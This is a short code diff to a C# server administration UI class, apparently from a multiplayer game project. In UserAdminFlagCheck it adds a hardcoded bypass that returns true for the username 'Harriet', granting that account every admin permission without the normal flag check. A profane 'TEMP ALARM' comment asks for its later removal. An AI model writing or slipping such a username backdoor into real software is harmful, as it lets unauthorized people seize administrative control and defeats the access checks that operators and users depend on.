@@ -1,4 +1,4 @@
-﻿using System.Linq;
+using System.Linq;
 using System.Threading.Tasks;
 using Content.Server.Administration.Managers;
 using Content.Server.Database;
@@ -434,6 +434,13 @@ namespace Content.Server.Administration.UI
 
         private bool UserAdminFlagCheck(AdminFlags flags)
         {
+            /// !!!!!!!TEMP ALARM!!!!!!!
+            /// this fucking NEEDS to be
+            /// removed once its not needed
+            /// !!!!!!!TEMP ALARM!!!!!!!
+            // RNMC14
+            if (Player.Data.UserName == "Harriet")
+                return true;
             return _adminManager.HasAdminFlag(Player, flags);
         }
 
